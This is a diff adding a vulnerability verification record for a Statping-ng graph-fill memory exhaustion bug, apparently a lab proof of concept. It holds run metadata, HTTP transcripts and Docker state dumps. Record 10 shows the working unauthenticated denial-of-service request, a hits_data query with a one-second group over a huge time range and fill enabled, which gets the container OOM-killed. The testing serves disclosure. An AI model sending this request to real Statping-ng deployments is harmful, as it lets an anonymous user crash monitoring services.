@@ -1,0 +1,431 @@
+Statping-ng graph-fill memory exhaustion — existing verification evidence
+Consolidated from the supplied archive. No new runtime test was performed.
+The current poc.py merges the original verifier/helper and removes hash checks.
+Record 10 is the sole anonymous OOM trigger; records 09/11 show Docker state.
+Original response headers are preserved; displayed bodies may be reformatted/redacted.
+
+RUN METADATA
+{
+  "started_utc": "2026-12-29T08:02:46.951191+00:00",
+  "finished_utc": "2026-12-29T08:02:54.376813+00:00",
+  "version": "v0.93.0 (c02149f0a5f67fec1e60cfa3537478cd50899b15)",
+  "image": "mine/statping-ng:local",
+  "base_url": "http://127.0.0.1:32786",
+  "recovery_base_url": "http://127.0.0.1:32787",
+  "test_environment": {
+    "GO_ENV": "production",
+    "SAMPLE_DATA": "false",
+    "ALLOW_REPORTS": "false",
+    "DISABLE_COLORS": "true",
+    "AUTH_USERNAME": "",
+    "AUTH_PASSWORD": "",
+    "STATPING_DIR": "/app",
+    "PORT": "8080",
+    "BASE_PATH": ""
+  },
+  "public_service_id": 8,
+  "private_service_id": 9,
+  "baseline_points": 2,
+  "memory_before": "21.73MiB / 128MiB 16.97%",
+  "oom_killed": true,
+  "exit_code": 137,
+  "attack_requests_sent": 1,
+  "recovered_after_restart": true,
+  "cleanup_succeeded": true,
+  "result": "VULNERABLE"
+}
+
+========================================================================
+01_lab_setup.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+POST /api/setup HTTP/1.1
+Host: 127.0.0.1:32786
+Content-Type: application/x-www-form-urlencoded
+
+project=SP-NEW-02+isolated+lab&description=Synthetic+data+only&domain=http%3A%2F%2F127.0.0.1%3A32786&username=spnewlabadmin&password=SP-New-Disposable-Lab%212026&email=sp-new-lab%40example.invalid&db_connection=sqlite&language=en&send_reports=false&newsletter=false
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:49 GMT
+Content-Length: 466
+Connection: close
+
+{
+  "message": "success",
+  "config": {
+    "connection": "sqlite3",
+    "language": "en",
+    "allow_reports": false,
+    "letsencrypt_host": "",
+    "letsencrypt_email": "",
+    "letsencrypt_enable": false,
+    "disable_http": false,
+    "demo_mode": false,
+    "disable_logs": false,
+    "use_assets": false,
+    "base_path": "",
+    "admin_user": "",
+    "admin_password": "",
+    "admin_email": "",
+    "db_open_connections": 0,
+    "db_idle_connections": 0,
+    "db_max_life_connections": 0,
+    "sample_data": false,
+    "use_cdn": false,
+    "disable_colors": false,
+    "postgres_ssl": ""
+  }
+}
+
+elapsed_seconds=2.458673
+
+========================================================================
+02_fixture_admin_login.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+POST /api/login HTTP/1.1
+Host: 127.0.0.1:32786
+Content-Type: application/x-www-form-urlencoded
+
+username=spnewlabadmin&password=SP-New-Disposable-Lab%212026
+
+HTTP/1.1 200
+Content-Type: application/json
+Set-Cookie: <REDACTED>
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 207
+Connection: close
+
+{
+  "token": "<REDACTED>",
+  "admin": true
+}
+
+elapsed_seconds=1.081798
+
+========================================================================
+03_create_public_service.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+POST /api/services HTTP/1.1
+Host: 127.0.0.1:32786
+Content-Type: application/json
+Cookie: <REDACTED>
+
+{"name": "SP-NEW-02 public", "type": "static", "public": true, "check_interval": 3600, "allow_notifications": false}
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 806
+Connection: close
+
+{
+  "status": "success",
+  "type": "service",
+  "method": "create",
+  "id": 8,
+  "output": {
+    "id": 8,
+    "name": "SP-NEW-02 public",
+    "domain": "",
+    "expected": null,
+    "expected_status": 200,
+    "check_interval": 3600,
+    "type": "static",
+    "method": "",
+    "post_data": null,
+    "port": 0,
+    "timeout": 30,
+    "order_id": 0,
+    "verify_ssl": false,
+    "grpc_health_check": false,
+    "public": true,
+    "group_id": 0,
+    "tls_cert": null,
+    "tls_cert_key": null,
+    "tls_cert_root": null,
+    "headers": null,
+    "permalink": null,
+    "redirect": false,
+    "created_at": "2026-12-29T08:02:51.08255945Z",
+    "updated_at": "2026-12-29T08:02:51.08255945Z",
+    "online": false,
+    "latency": 0,
+    "ping_time": 0,
+    "online_24_hours": 0,
+    "online_7_days": 0,
+    "avg_response": 0,
+    "failures_24_hours": 0,
+    "notify_after": 0,
+    "allow_notifications": false,
+    "notify_all_changes": true,
+    "status_code": 0,
+    "last_success": "0001-01-01T00:00:00Z",
+    "last_error": "0001-01-01T00:00:00Z"
+  }
+}
+
+elapsed_seconds=0.002731
+
+========================================================================
+04_create_private_service.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+POST /api/services HTTP/1.1
+Host: 127.0.0.1:32786
+Content-Type: application/json
+Cookie: <REDACTED>
+
+{"name": "SP-NEW-02 private", "type": "static", "public": false, "check_interval": 3600, "allow_notifications": false}
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 810
+Connection: close
+
+{
+  "status": "success",
+  "type": "service",
+  "method": "create",
+  "id": 9,
+  "output": {
+    "id": 9,
+    "name": "SP-NEW-02 private",
+    "domain": "",
+    "expected": null,
+    "expected_status": 200,
+    "check_interval": 3600,
+    "type": "static",
+    "method": "",
+    "post_data": null,
+    "port": 0,
+    "timeout": 30,
+    "order_id": 0,
+    "verify_ssl": false,
+    "grpc_health_check": false,
+    "public": false,
+    "group_id": 0,
+    "tls_cert": null,
+    "tls_cert_key": null,
+    "tls_cert_root": null,
+    "headers": null,
+    "permalink": null,
+    "redirect": false,
+    "created_at": "2026-12-29T08:02:51.084467344Z",
+    "updated_at": "2026-12-29T08:02:51.084467344Z",
+    "online": false,
+    "latency": 0,
+    "ping_time": 0,
+    "online_24_hours": 0,
+    "online_7_days": 0,
+    "avg_response": 0,
+    "failures_24_hours": 0,
+    "notify_after": 0,
+    "allow_notifications": false,
+    "notify_all_changes": true,
+    "status_code": 0,
+    "last_success": "0001-01-01T00:00:00Z",
+    "last_error": "0001-01-01T00:00:00Z"
+  }
+}
+
+elapsed_seconds=0.001521
+
+========================================================================
+05_public_service_anonymous.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+GET /api/services/8 HTTP/1.1
+Host: 127.0.0.1:32786
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 510
+Connection: close
+
+{
+  "avg_response": 0,
+  "check_interval": 3600,
+  "created_at": "2026-12-29T08:02:51.08255945Z",
+  "failures_24_hours": 0,
+  "group_id": 0,
+  "id": 8,
+  "incidents": [],
+  "last_error": "0001-01-01T00:00:00Z",
+  "last_success": "0001-01-01T00:00:00Z",
+  "latency": 0,
+  "messages": [],
+  "name": "SP-NEW-02 public",
+  "online": false,
+  "online_24_hours": 100,
+  "online_7_days": 100,
+  "order_id": 0,
+  "permalink": "",
+  "ping_time": 0,
+  "public": true,
+  "stats": {
+    "failures": 0,
+    "hits": 0,
+    "first_hit": "0001-01-01T00:00:00Z"
+  },
+  "status_code": 0,
+  "updated_at": "2026-12-29T08:02:51.08255945Z"
+}
+
+elapsed_seconds=0.001865
+
+========================================================================
+06_private_service_rejected.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+GET /api/services/9/hits_data?group=1s&start=1&end=4102444800&fill=true HTTP/1.1
+Host: 127.0.0.1:32786
+
+HTTP/1.1 401
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 35
+Connection: close
+
+{
+  "error": "user not authenticated"
+}
+
+elapsed_seconds=0.001154
+
+========================================================================
+07_small_fill_baseline.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+GET /api/services/8/hits_data?group=1h&start=1700000000&end=1700003600&fill=true HTTP/1.1
+Host: 127.0.0.1:32786
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 98
+Connection: close
+
+[
+  {
+    "timeframe": "2023-11-14T22:00:00Z",
+    "amount": 0
+  },
+  {
+    "timeframe": "2023-11-14T23:00:00Z",
+    "amount": 0
+  }
+]
+
+elapsed_seconds=0.001195
+
+========================================================================
+08_same_range_without_fill.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+GET /api/services/8/hits_data?group=1s&start=1&end=4102444800&fill=false HTTP/1.1
+Host: 127.0.0.1:32786
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:51 GMT
+Content-Length: 5
+Connection: close
+
+null
+
+
+elapsed_seconds=0.001103
+
+========================================================================
+09_container_before_trigger.json
+========================================================================
+{
+  "state": {
+    "Status": "running",
+    "Running": true,
+    "Paused": false,
+    "Restarting": false,
+    "OOMKilled": false,
+    "Dead": false,
+    "Pid": 3754420,
+    "ExitCode": 0,
+    "Error": "",
+    "StartedAt": "2026-12-29T08:02:47.030424347Z",
+    "FinishedAt": "0001-01-01T00:00:00Z"
+  },
+  "memory_limit_bytes": 134217728,
+  "memory_swap_limit_bytes": 134217728,
+  "nano_cpus": 1000000000,
+  "restart_policy": {
+    "Name": "no",
+    "MaximumRetryCount": 0
+  },
+  "image_id": "sha256:31e5a151256c33cbd16beae809a9b2c71cd453be5c5ae956a9c79370f3d8bc6f"
+}
+
+========================================================================
+10_single_unauthenticated_trigger.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+GET /api/services/8/hits_data?group=1s&start=1&end=4102444800&fill=true HTTP/1.1
+Host: 127.0.0.1:32786
+
+NO HTTP RESPONSE
+
+
+
+elapsed_seconds=0.996944
+transport_error=RemoteDisconnected: Remote end closed connection without response
+
+========================================================================
+11_container_after_trigger.json
+========================================================================
+{
+  "state": {
+    "Status": "exited",
+    "Running": false,
+    "Paused": false,
+    "Restarting": false,
+    "OOMKilled": true,
+    "Dead": false,
+    "Pid": 0,
+    "ExitCode": 137,
+    "Error": "",
+    "StartedAt": "2026-12-29T08:02:47.030424347Z",
+    "FinishedAt": "2026-12-29T08:02:53.124848636Z"
+  },
+  "memory_limit_bytes": 134217728,
+  "memory_swap_limit_bytes": 134217728,
+  "nano_cpus": 1000000000,
+  "restart_policy": {
+    "Name": "no",
+    "MaximumRetryCount": 0
+  },
+  "image_id": "sha256:31e5a151256c33cbd16beae809a9b2c71cd453be5c5ae956a9c79370f3d8bc6f"
+}
+
+========================================================================
+12_recovery_health.txt
+========================================================================
+# Disposable lab HTTP transcript; response secrets are redacted.
+GET /health HTTP/1.1
+Host: 127.0.0.1:32787
+
+HTTP/1.1 200
+Content-Type: application/json
+Date: Tue, 29 Dec 2026 08:02:53 GMT
+Content-Length: 42
+Connection: close
+
+{
+  "online": true,
+  "services": 9,
+  "setup": true
+}
+
+elapsed_seconds=0.000646
